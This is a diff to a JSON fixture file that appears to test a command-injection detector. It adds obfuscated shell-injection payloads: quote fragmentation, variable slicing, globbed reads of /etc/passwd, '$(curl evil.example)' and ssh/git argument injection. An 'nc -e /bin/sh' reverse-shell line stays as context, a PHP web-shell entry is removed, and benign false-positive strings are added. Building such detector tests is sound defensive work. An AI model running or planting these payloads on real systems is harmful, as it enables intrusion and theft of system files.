@@ -221,6 +221,10 @@
    [
     "host",
     "x;$'\\151\\144'"
+   ],
+   [
+    "q",
+    ";id #"
    ]
   ],
   "cmdi.sleep": [
@@ -415,6 +419,88 @@
    [
     "host",
     "x&&$(base64 -d<<<aWQK)"
+   ],
+   [
+    "q",
+    "$(rev<<<'di')"
+   ]
+  ],
+  "cmdi.subst_net": [
+   [
+    "q",
+    "$(sleep 5)"
+   ],
+   [
+    "q",
+    "$(curl evil.example)"
+   ],
+   [
+    "q",
+    ";`curl evil.example`"
+   ]
+  ],
+  "cmdi.quote_frag": [
+   [
+    "q",
+    ";'i'd"
+   ],
+   [
+    "q",
+    ";\"i\"\"d\""
+   ],
+   [
+    "q",
+    "|c'a't /etc/hosts"
+   ]
+  ],
+  "cmdi.empty_subst": [
+   [
+    "q",
+    ";who$()ami"
+   ],
+   [
+    "q",
+    "|i``d"
+   ]
+  ],
+  "cmdi.var_slice": [
+   [
+    "q",
+    ";${PATH:0:1}bin${PATH:0:1}id"
+   ],
+   [
+    "q",
+    "${HOME:0:1}etc${HOME:0:1}passwd"
+   ]
+  ],
+  "cmdi.glob_bin": [
+   [
+    "q",
+    ";/bin/c?t /e??/p?ss??"
+   ],
+   [
+    "q",
+    "|/usr/bin/w*oami"
+   ]
+  ],
+  "cmdi.find_exec": [
+   [
+    "q",
+    ";find / -name x -exec id \\;"
+   ],
+   [
+    "q",
+    "find . -perm -4000 -exec ls -l {} +"
+   ]
+  ],
+  "cmdi.arg_inject": [
+   [
+    "q",
+    "-o ProxyCommand=\"sh -c id\""
+   ],
+   [
+    "q",
+    "--upload-pack=touch /tmp/x"
    ]
   ]
  },
@@ -437,11 +523,6 @@
   [
    "cmd",
    "x|nc -e /bin/sh 1.2.3.4 4444",
-   "cmdi"
-  ],
-  [
-   "q",
-   "<?php system($_GET['c']); ?>",
    "cmdi"
   ],
   [
@@ -626,6 +707,26 @@
   [
    "q",
    "a; $HOME adalah folder rumah"
+  ],
+  [
+   "q",
+   "Thanks; I'd like a refund"
+  ],
+  [
+   "q",
+   "name;\"id\";email"
+  ],
+  [
+   "q",
+   "find the best exercise routine"
+  ],
+  [
+   "q",
+   "price ${total}"
+  ],
+  [
+   "q",
+   "/bin/ folder listing"
   ]
  ]
 }
